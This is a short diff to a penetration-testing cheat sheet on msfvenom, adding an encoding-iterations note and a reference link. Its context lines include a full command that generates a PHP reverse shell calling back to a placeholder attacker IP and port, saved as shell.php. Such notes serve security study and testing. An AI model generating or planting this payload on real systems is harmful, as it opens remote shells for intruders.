@@ -3,6 +3,10 @@
 * Ref: https://www.offensive-security.com/metasploit-unleashed/msfvenom/
 * msfvenom -a x86 --platform Windows ...
 * **List payload: msfvenom -l payloads**
+* -i 10: 10 iteration: 
+
+Refs:
+* https://medium.com/@PenTest_duck/offensive-msfvenom-from-generating-shellcode-to-creating-trojans-4be10179bb86
 
 Web:
 * PHP: `msfvenom -p php/reverse_php LHOST=Attacker_IP LPORT=Attacker_Listener_Port -f raw > shell.php`
